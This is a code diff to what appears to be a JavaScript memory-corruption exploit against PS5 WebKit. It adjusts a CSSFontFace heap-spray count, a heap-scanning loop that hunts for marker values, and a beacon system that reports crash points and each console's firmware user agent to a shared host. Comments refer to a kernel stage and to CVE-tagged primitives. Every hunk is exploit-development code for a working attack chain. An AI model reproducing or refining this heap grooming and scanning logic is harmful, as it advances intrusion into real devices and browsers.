@@ -1,18 +1,5 @@
 //#region Constants
-// Carrier count selects which heap cluster the CSSFontFace victim lands in; no single
-// count calibrates reliably at firstDup=17, so rotate a spread across loads. We rotate via
-// Date.now() (each fresh WebContent load has a distinct timestamp) instead of localStorage:
-// PS5 WebKit backs localStorage with a SQLite WAL DB that opens 3 fds and would itself
-// perturb the heap. This storage-free rotation keeps firstDup unaffected.
-function _faceCarrierCount() {
-  if (typeof globalThis !== 'undefined' && globalThis.FACE_CARRIER_COUNT) return globalThis.FACE_CARRIER_COUNT;
-  var sweep = [2000, 3000, 1500, 1000, 2500, 768, 500, 256];
-  var i = (Date.now() >>> 4) % sweep.length;
-  if (typeof globalThis !== 'undefined') { globalThis._faceSweepIdx = i; globalThis._faceCarriers = sweep[i]; }
-  return sweep[i];
-}
-const FACE_CARRIER_COUNT = _faceCarrierCount();
-if (typeof globalThis !== 'undefined' && !globalThis._faceCarriers) globalThis._faceCarriers = FACE_CARRIER_COUNT;
+const FACE_CARRIER_COUNT = (typeof globalThis !== 'undefined' && globalThis.FACE_CARRIER_COUNT) ? globalThis.FACE_CARRIER_COUNT : 2000;
 // Runtime geometry variant: default is the tuned 1700-pair lottery chain.
 // Set window.PAIR_VARIANT='small' for the 1200-pair memory experiment.
 const VARIANT_SMALL = typeof globalThis !== 'undefined' && globalThis.PAIR_VARIANT === 'small';
@@ -702,7 +689,7 @@ function init_fontface() {
   void probe_face.loaded;
   beacon(
     'BOOT',
-    `rev=packed-winnerview-self-read1+winscan+linemodel2|arm=trigger|pairs=${STREAM_PAIR_COUNT}|faceSpray=${FACE_CARRIER_COUNT}|backend=classic-bmalloc|earlyStringIdx=${EARLY_STRING_INDEX}|earlyDashIdx=${EARLY_DASH_INDEX}|stageBiasCells=${STAGE_BIAS_CELLS}|keyNonce=0x${hex32(BASE0_HIGH)}`,
+    `rev=packed-winnerview-self-read1+winscan+linemodel2|arm=trigger|abArm=${(typeof globalThis !== 'undefined' && globalThis.AB_ARM) ? globalThis.AB_ARM : 'control'}|pairs=${STREAM_PAIR_COUNT}|faceSpray=${FACE_CARRIER_COUNT}|backend=classic-bmalloc|earlyStringIdx=${EARLY_STRING_INDEX}|earlyDashIdx=${EARLY_DASH_INDEX}|stageBiasCells=${STAGE_BIAS_CELLS}|keyNonce=0x${hex32(BASE0_HIGH)}`,
   );
   beacon(
     'SETUP',
@@ -1622,13 +1609,12 @@ function run_preplaced_graph(idx, plan) {
             const cb3 = list[li];
             if (!cb3 || seenC[cb3]) continue;
             seenC[cb3] = 1;
-            send_beacon_sync('SCANCHUNK', 'cb=0x' + hex64(cb3) + '|v=0x' + hex64(v));
+            beacon('SCANCHUNK', 'cb=0x' + hex64(cb3) + '|v=0x' + hex64(v)); // async: <=13/scan, non-blocking
             for (let pg = 0; pg < CHUNK_SIZE / PAGE_SIZE; pg++) {
               const pgb = cb3 + pg * PAGE_SIZE;
               const hits = pageMarkers(pgb, v);
               for (let hi = 0; hi < hits.length; hi++) {
                 if (exactAt(hits[hi] + 8, v2)) return hits[hi];
-                send_beacon_sync('FINDMISS', 'a=0x' + hex64(hits[hi]) + '|v2=0x' + hex64(v2));
               }
             }
           }
@@ -2083,17 +2069,17 @@ function beacon(tag, data) {
 // that localize a crash (and the probe verdicts) use a synchronous POST so the
 // marker is on the server before execution continues.
 const SYNC_BEACON_TAGS = {
+  // Diagnostic: make early staging beacons sync so they survive a native WebProcess crash (14.10
+  // dies before the kernel stage and loses its async beacons). SETUP=pre-groom, BOOT=native targets
+  // built, RESOLVE=post-setup. The last of these a 14.10 run emits pinpoints where it dies.
+  SETUP: 1,
+  BOOT: 1,
+  RESOLVE: 1,
+  ROUNDTRIP_GATE: 1,
   STACK_CAPTURED: 1,
-  POC_RESULT: 1,
+  POC_RESULT: 0, // async: per-round blocking XHR dominated VPS runtime (~0.11s RTT x ~150 rounds); local lands with instant beacons so no sync-yield is needed. Flip to 1 to restore per-round crash localization.
   POC_DONE: 1,
   VERDICT: 1,
-  CVE_PRIM: 1,
-  CVE_DIAG: 1,
-  CVE_RAB: 1,
-  CVE_ENTRY: 1,
-  CVE_FFPROBE: 1,
-  CVE_HANDOFF: 1,
-  CVE_MODULE: 1,
   POC: 1,
   P298: 1,
   P299: 1,
@@ -2225,12 +2211,35 @@ const SYNC_BEACON_TAGS = {
   P422: 1,
 };
 
+let BEACON_SID = null;
+let BEACON_HELLO = false;
+function beacon_qs() {
+  // Per-load random id so multiple consoles hitting the shared host demux in one log; fire a one-time
+  // HELLO carrying the UA (console number + firmware) the first time any beacon is sent.
+  if (BEACON_SID === null) BEACON_SID = (Math.floor(Math.random() * 0x100000000) >>> 0).toString(16).padStart(8, '0') + (Math.floor(Math.random() * 0x100000000) >>> 0).toString(16).padStart(8, '0');
+  if (!BEACON_HELLO) {
+    BEACON_HELLO = true;
+    try {
+      const xh = new XMLHttpRequest();
+      xh.open('POST', '/beacon/HELLO?s=' + BEACON_SID, false);
+      xh.send('sid=' + BEACON_SID + '|ua=' + ((typeof navigator !== 'undefined' && navigator.userAgent) || '?'));
+    } catch (e) {}
+  }
+  return '?s=' + BEACON_SID;
+}
+
+function page_status(tag, data) {
+  // Notify the on-page tester banner (index.html) for every beacon; pure UI, never affects the run.
+  try { if (window.PAGE_STATUS) window.PAGE_STATUS(tag, typeof data === 'string' ? data : String(data), BEACON_SID); } catch (e) {}
+}
+
 function send_beacon_sync(tag, data) {
   try {
     const xhr = new XMLHttpRequest();
-    xhr.open('POST', `/beacon/${tag}`, false);
+    xhr.open('POST', '/beacon/' + tag + beacon_qs(), false);
     xhr.send(typeof data === 'string' ? data : String(data));
   } catch (error) {}
+  page_status(tag, data);
 }
 
 function flush_beacons() {
@@ -2245,7 +2254,8 @@ function flush_beacons() {
       continue;
     }
     try {
-      navigator.sendBeacon(`/beacon/${tag}`, data);
+      navigator.sendBeacon('/beacon/' + tag + beacon_qs(), data);
+      page_status(tag, data);
     } catch (error) {}
   }
 }
